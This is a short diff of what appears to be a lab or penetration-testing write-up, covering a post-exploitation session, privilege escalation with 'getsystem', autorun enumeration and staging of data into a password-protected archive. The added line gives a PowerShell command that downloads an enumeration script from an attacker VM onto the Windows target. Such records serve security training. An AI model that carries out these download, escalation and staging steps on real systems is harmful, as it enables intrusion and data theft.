@@ -66,7 +66,7 @@ Upon execution, the following session was established:
 - Was NOT expecting `getsystem` to work at all!
 
 **Custom Script:**
-Deployed `enum.ps1` to gather registry keys related to autoruns. Output appended to `staging_data.txt`.
+Used `enum.ps1` on Kali VM, downloaded it to the Windows 10 VM by using `iwr -uri http://10.0.17.40:9001/enum.ps1 -o C:\Users\champuser\Downloads\enum.ps1`. The script contents on Kali:
 
 **Staging:**
 Data compressed using `7z a -p[password] data.7z staging_data.txt`.
